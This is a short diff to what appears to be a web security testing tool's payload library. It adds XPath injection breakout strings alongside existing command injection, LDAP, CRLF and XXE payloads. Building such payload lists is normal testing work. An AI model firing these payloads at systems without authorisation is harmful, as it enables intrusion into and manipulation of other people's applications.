@@ -37,6 +37,9 @@ _LIBRARY: dict[str, dict[str, tuple[str, list[str]]]] = {
         "Command injection": ("OS command separators", [
             ";id", "|id", "&&id", "`id`", "$(id)", "; sleep 5", "| ping -n 5 127.0.0.1", "%0a id"]),
         "LDAP injection": ("LDAP filter breakouts", ["*", "*)(uid=*", "*)(|(uid=*", "admin*", "*)(objectClass=*"]),
+        "XPath injection": ("XPath/XQuery filter breakouts", [
+            "' or '1'='1", "\" or \"1\"=\"1", "' or ''='", "x' or 1=1 or 'x'='y", "*", "'] | //* | //['",
+            "' or name()='username' or 'a'='a", "count(/*)=1 or '1'='1"]),
         "CRLF injection": ("Header/response splitting", [
             "%0d%0aSet-Cookie:wyrm=1", "%0d%0aX-Injected:1", "\\r\\nX-Injected:1", "%E5%98%8a%E5%98%8dX-Injected:1"]),
         "XXE": ("XML external entity bodies", [
